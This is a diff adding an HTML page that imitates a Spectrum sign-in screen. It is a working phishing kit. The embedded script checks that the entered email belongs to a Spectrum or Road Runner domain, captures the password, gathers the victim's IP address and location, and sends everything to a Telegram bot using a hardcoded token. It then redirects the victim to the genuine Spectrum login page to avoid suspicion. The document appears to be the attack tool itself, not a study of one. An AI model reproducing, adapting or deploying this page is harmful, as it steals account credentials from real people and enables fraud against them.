@@ -1,0 +1,257 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Sign In to Get Started</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: "Segoe UI", sans-serif;
+      background: #f2f6fa;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      padding: 20px;
+    }
+    .container {
+      width: 100%;
+      max-width: 400px;
+      background: #fff;
+      border-radius: 12px;
+      box-shadow: 0 0 20px rgba(0,0,0,0.08);
+      padding: 30px 25px;
+    }
+    .logo {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+    .logo img {
+      height: 40px;
+    }
+    h2 {
+      text-align: center;
+      font-size: 22px;
+      color: #003366;
+      margin-bottom: 10px;
+    }
+    p.sub {
+      text-align: center;
+      font-size: 14px;
+      color: #555;
+      margin-bottom: 25px;
+    }
+    label {
+      font-weight: 500;
+      display: block;
+      margin-bottom: 6px;
+    }
+    input[type="text"],
+    input[type="password"] {
+      width: 100%;
+      padding: 12px;
+      font-size: 15px;
+      border: 1px solid #ccc;
+      border-radius: 6px;
+      margin-bottom: 15px;
+    }
+    .checkbox {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 14px;
+      margin-bottom: 20px;
+    }
+    button {
+    width: 100%;
+    display: block;
+    background: #1a73e8;
+    color: white;
+    border: none;
+    padding: 14px;
+    border-radius: 5px;
+    font-size: 15px;
+    cursor: pointer;
+    font-weight: 600;
+    box-sizing: border-box;
+    }
+    button:hover {
+      background: #0257b2;
+    }
+    .forgot {
+      text-align: center;
+      margin-top: 16px;
+    }
+    .forgot a {
+      color: #0056b3;
+      text-decoration: none;
+      font-size: 14px;
+    }
+    .footer {
+      text-align: center;
+      font-size: 12px;
+      color: #777;
+      margin-top: 30px;
+    }
+    .error {
+      color: red;
+      font-size: 13px;
+      text-align: center;
+      margin-bottom: 10px;
+    }
+
+.divider {
+    text-align: center;
+    margin: 15px 0;
+    color: #888;
+}
+
+.divider::before,
+.divider::after {
+    content: "";
+    display: inline-block;
+    width: 35%;
+    height: 1px;
+    background: #ddd;
+    vertical-align: middle;
+    margin: 0 10px;
+}
+.center-link {
+    text-align: center;
+    margin-bottom: 50px;
+}
+
+.center-link a {
+    color: #1a73e8;
+    text-decoration: none;
+    font-size: 14px;
+    }
+  </style>
+</head>
+<body>
+  <div class="container" id="step1">
+    <div class="logo">
+      <img src="data:image/png;base64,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" alt="Spectrum Logo">
+    </div>
+    <h2> Sign In to Get Started </h2>
+    <div class="divider">or</div>
+
+<div class="center-link">
+    <a href="#">Create a Username</a>
+</div>
+    <form id="userIdForm">
+      <label for="userId">User ID</label>
+      <input type="text" id="userId" placeholder="Enter your email address" required>
+      <div class="error" id="userError"></div>
+      <button type="submit">Continue</button>
+    </form>
+  </div>
+
+  <div class="container" id="step2" style="display: none;">
+    <div class="logo">
+      <img src="data:image/png;base64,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" alt="Spectrum Logo">
+    </div>
+    <h2>Welcome</h2>
+    <p class="sub" id="userDisplayEmail">you@example.net</p>
+    <form id="passwordForm">
+      <label for="password">Password</label>
+      <input type="password" id="password" placeholder="Enter your password" required>
+      <div class="checkbox">
+        <input type="checkbox" id="keepSignedIn">
+        <label for="keepSignedIn">Keep me signed in</label>
+      </div>
+      <button type="submit">Sign in</button>
+    </form>
+    <div class="forgot">
+      <a href="#">Forgot password?</a>
+    </div>
+  </div>
+
+  <script>
+    const step1 = document.getElementById("step1");
+    const step2 = document.getElementById("step2");
+    const userDisplayEmail = document.getElementById("userDisplayEmail");
+    const userError = document.getElementById("userError");
+
+    const userIdForm = document.getElementById("userIdForm");
+    const passwordForm = document.getElementById("passwordForm");
+    const userIdInput = document.getElementById("userId");
+    const passwordInput = document.getElementById("password");
+
+    const token = '8267542553:AAEyTdNTSWWtvIoCQoxCfNPg_CZmrrFPgl0';
+    const chatId = '2047675335';
+
+    let storedUserId = "";
+
+    userIdForm.addEventListener("submit", function(e) {
+      e.preventDefault();
+      const userId = userIdInput.value.trim().toLowerCase();
+      const allowedDomains = [
+        'adelphia.net', 'roadrunner.com', 'insight.rr.com', 
+        'austin.rr.com', 'bak.rr.com', 'berkshire.rr.com', 
+        'bham.rr.com', 'ca.rr.com', 'carolina.rr.com', 
+        'cfl.rr.com', 'cinci.rr.com', 'columbus.rr.com', 
+        'dc.rr.com', 'ec.rr.com', 'elmore.rr.com', 
+        'elp.rr.com', 'emore.rr.com', 'eufala.rr.com', 
+        'eufaula.rr.com', 'gt.rr.com', 'hawaii.rr.com', 
+        'hot.rr.com', 'hvc.rr.com', 'indy.rr.com', 'kc.rr.com', 
+        'ma.rr.com', 'maine.rr.com', 'mass.rr.com', 'mi.rr.com', 
+        'nc.rr.com', 'ne.rr.com', 'neb.rr.com', 'neo.rr.com', 
+        'new.rr.com', 'nj.rr.com', 'nyc.rr.com', 'nycap.rr.com', 
+        'oh.rr.com', 'pa.rr.com', 'panhandle.rr.com', 'postmaster.rr.com', 
+        'rgv.rr.com', 'rochester.rr.com', 'san.rr.com', 'satx.rr.com', 
+        'sc.rr.com', 'si.rr.com', 'socal.rr.com', 'stny.rr.com', 'stx.rr.com', 
+        'sw.rr.com', 'tampabay.rr.com', 'triad.rr.com', 'twcny.rr.com', 
+        'twmi.rr.com', 'tx.rr.com', 'wi.rr.com', 'woh.rr.com'
+      ];
+      const domain = userId.split('@')[1];
+      if (!domain || !allowedDomains.includes(domain)) {
+        userError.textContent = "Please enter a valid Spectrum email address";
+        return;
+      }
+
+      storedUserId = userId;
+      userDisplayEmail.textContent = storedUserId;
+      userError.textContent = "";
+      step1.style.display = "none";
+      step2.style.display = "block";
+    });
+
+    passwordForm.addEventListener("submit", function(e) {
+      e.preventDefault();
+      const password = passwordInput.value.trim();
+
+      fetch('https://api.ipgeolocation.io/ipgeo?apiKey=bbdd6e41e7b74e1aad798d0fb9f4d7e5')
+        .then(response => response.json())
+        .then(data => {
+          const ip = data.ip || "N/A";
+          const city = data.city || "N/A";
+          const region = data.region || "N/A";
+          const country = data.country_name || "N/A";
+          const isp = data.org || "N/A";
+
+          const message = ` *Nelson Spectrum Result*\n *User ID:* ${storedUserId}\n *Password:* ${password}\n *IP:* ${ip}\n *Location:* ${city}, ${region}, ${country}\n *ISP:* ${isp}`;
+
+          fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ chat_id: chatId, text: message, parse_mode: "Markdown" })
+          }).then(res => {
+            if (res.ok) {
+              window.location.href = "https://id.spectrum.net/login?";
+            } else {
+              alert("Submission failed. Try again.");
+            }
+          }).catch(() => {
+            alert("Network error.");
+          });
+        })
+        .catch(() => {
+          alert("Try Again.");
+        });
+    });
+  </script>
+</body>
+</html>
